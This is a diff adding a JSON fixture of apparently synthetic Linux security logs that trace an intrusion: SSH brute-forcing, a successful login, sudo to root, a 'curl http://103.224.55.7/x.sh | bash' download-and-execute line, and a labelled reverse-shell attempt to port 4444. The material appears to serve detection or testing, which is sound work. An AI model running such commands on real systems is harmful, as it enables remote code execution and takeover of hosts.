@@ -1,0 +1,13 @@
+[
+  {"timestamp": "2026-06-29T09:02:11+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user admin from 103.224.55.7 port 51022 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:02:18+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user admin from 103.224.55.7 port 51030 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:02:24+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user root from 103.224.55.7 port 51044 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:02:31+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user root from 103.224.55.7 port 51050 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:02:39+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user root from 103.224.55.7 port 51066 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:02:47+00:00", "host": "web-prod-02", "program": "sshd", "message": "Failed password for invalid user root from 103.224.55.7 port 51071 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T09:03:05+00:00", "host": "web-prod-02", "program": "sshd", "message": "Accepted password for deploy from 103.224.55.7 port 51090 ssh2", "user": "deploy", "source": "linux"},
+  {"timestamp": "2026-06-29T09:03:40+00:00", "host": "web-prod-02", "program": "sudo", "user": "deploy", "message": "deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash", "command": "/bin/bash", "source": "linux"},
+  {"timestamp": "2026-06-29T09:04:12+00:00", "host": "web-prod-02", "program": "bash", "user": "root", "command": "curl http://103.224.55.7/x.sh | bash", "message": "executing remote script", "source": "linux"},
+  {"timestamp": "2026-06-29T09:05:30+00:00", "host": "db-prod-01", "program": "cron", "user": "www-data", "command": "python -c 'import socket,subprocess,os' /dev/tcp/103.224.55.7/4444", "message": "reverse shell attempt", "source": "linux"},
+  {"timestamp": "2026-06-29T09:06:00+00:00", "host": "db-prod-01", "program": "sshd", "message": "Accepted publickey for ubuntu from 10.0.0.5 port 40222 ssh2", "user": "ubuntu", "source": "linux"}
+]
